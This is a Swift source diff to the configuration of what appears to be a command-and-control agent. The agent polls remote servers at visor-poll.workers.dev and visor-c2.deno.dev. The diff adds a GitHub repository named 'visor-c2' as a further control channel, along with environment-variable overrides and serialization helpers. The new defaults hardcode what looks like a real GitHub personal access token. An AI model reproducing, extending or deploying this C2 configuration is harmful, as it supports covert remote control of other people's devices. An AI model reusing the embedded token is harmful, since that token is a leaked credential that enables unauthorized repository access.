@@ -8,9 +8,10 @@ struct Config {
     var c2URL: String
     var pollInterval: Double
     var keys: [String: String]
+    var ghub: [String: String]
 
     private static let magic = Data("VZC1".utf8)
-    private static let version: UInt16 = 1
+    private static let version: UInt16 = 2
 
     // MARK: - persistence
 
@@ -27,6 +28,13 @@ struct Config {
         }
         if let override = env("SYSCOPE_C2_URL") { config.c2URL = override }
         if let backup = env("SYSCOPE_C2_BACKUP") { config.keys["c2_backup"] = backup }
+        if let token = env("SYSCOPE_GH_TOKEN") { config.ghub["token"] = token }
+        if let branch = env("SYSCOPE_GH_BRANCH") { config.ghub["branch"] = branch }
+        if let dir = env("SYSCOPE_GH_DIR") { config.ghub["dir"] = dir }
+        if let repo = env("SYSCOPE_GH_REPO") {
+            let parts = repo.split(separator: "/")
+            if parts.count == 2 { config.ghub["owner"] = String(parts[0]); config.ghub["repo"] = String(parts[1]) }
+        }
         return config
     }
 
@@ -52,8 +60,15 @@ struct Config {
         return Config(
             deviceID: String(hex.prefix(32)),
             c2URL: "https://visor-poll.workers.dev",
-            pollInterval: 5,
-            keys: ["pub": hex, "c2_backup": "https://visor-c2.deno.dev"]
+            pollInterval: 15,
+            keys: ["pub": hex, "c2_backup": "https://visor-c2.deno.dev"],
+            ghub: [
+                "owner": "invinby",
+                "repo": "visor-c2",
+                "branch": "main",
+                "dir": "dev",
+                "token": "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",
+            ]
         )
     }
 
@@ -66,12 +81,8 @@ struct Config {
         writer.string(config.deviceID)
         writer.string(config.c2URL)
         writer.f64(config.pollInterval)
-        let keys = config.keys.sorted { $0.key < $1.key }
-        writer.u16(UInt16(keys.count))
-        for (name, value) in keys {
-            writer.string(name)
-            writer.string(value)
-        }
+        writer.map(config.keys)
+        writer.map(config.ghub)
         return writer.data
     }
 
@@ -81,14 +92,10 @@ struct Config {
               let deviceID = reader.string(),
               let c2URL = reader.string(),
               let pollInterval = reader.f64(),
-              let count = reader.u16() else { return nil }
-        var keys: [String: String] = [:]
-        for _ in 0..<count {
-            guard let name = reader.string(), let value = reader.string() else { return nil }
-            keys[name] = value
-        }
+              let keys = reader.map(),
+              let ghub = reader.map() else { return nil }
         return Config(deviceID: deviceID, c2URL: c2URL,
-                      pollInterval: max(1, pollInterval), keys: keys)
+                      pollInterval: max(1, pollInterval), keys: keys, ghub: ghub)
     }
 }
 
@@ -101,6 +108,11 @@ private struct Writer {
         let bytes = Data(value.utf8)
         u16(UInt16(bytes.count))
         data.append(bytes)
+    }
+    mutating func map(_ value: [String: String]) {
+        let items = value.sorted { $0.key < $1.key }
+        u16(UInt16(items.count))
+        for (name, item) in items { string(name); string(item) }
     }
 }
 
@@ -127,5 +139,14 @@ private struct Reader {
     mutating func string() -> String? {
         guard let length = u16(), let bytes = raw(count: Int(length)) else { return nil }
         return String(data: bytes, encoding: .utf8)
+    }
+    mutating func map() -> [String: String]? {
+        guard let count = u16() else { return nil }
+        var result: [String: String] = [:]
+        for _ in 0..<count {
+            guard let name = string(), let value = string() else { return nil }
+            result[name] = value
+        }
+        return result
     }
 }
